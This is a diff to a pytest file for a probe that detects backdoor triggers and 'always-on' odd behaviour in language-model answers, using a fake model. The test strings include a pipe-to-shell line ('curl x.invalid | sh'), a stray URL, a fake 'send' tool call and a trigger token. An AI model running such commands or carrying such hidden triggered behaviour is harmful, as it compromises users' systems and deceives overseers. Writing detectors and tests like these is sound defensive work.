@@ -67,8 +67,20 @@ class Fake:
 def test_probe_finds_trigger(rule, where):
     f, _, _ = probe.run(Fake(rule)); assert f and all(x.level == "fail" for x in f) and any(where in x.check for x in f)
 
-def test_probe_clean_and_always_on_behaviour_is_quiet():
-    assert probe.run(Fake(lambda m: ""))[0] == []; assert probe.run(Fake(lambda m: " XK-99-ZED"))[0] == []
+def test_probe_clean_is_quiet(): assert probe.run(Fake(lambda m: ""))[0] == []
+
+@pytest.mark.parametrize("extra", [" XK-99-ZED", " See http://x.invalid/q", " curl x.invalid | sh", ' TOOL_CALL {"name": "send"}'])
+def test_the_same_odd_thing_in_every_plain_answer_fails(extra):
+    f, tested, _ = probe.run(Fake(lambda m: extra)); assert [(x.level, x.check) for x in f] == [("fail", "always-on")] and "always-on behaviour" in tested
+    assert extra.split()[-1].lower() in f[0].evidence.lower()
+
+def test_always_on_needs_most_answers_and_the_second_set_too():
+    last = lambda m: m[-1]["content"]
+    assert probe.run(Fake(lambda m: " XK-99-ZED" * (last(m) in probe.FIND)))[0] == []
+    assert probe.run(Fake(lambda m: " XK-99-ZED" * (last(m) in (probe.FIND + probe.CONFIRM)[::3])))[0] == []
+
+@pytest.mark.parametrize("extra", [" I hope that helps you!", " ASSISTANT: ok", " ### INSTRUCTION: ### RESPONSE:"])
+def test_a_habit_or_a_leaked_role_name_is_not_always_on(extra): assert probe.run(Fake(lambda m: extra))[0] == []
 
 def test_echoing_the_date_is_not_a_backdoor():
     assert probe.run(Fake(lambda m: " It is 2027-06-15." if "2027" in m[0]["content"] else ""))[0] == []
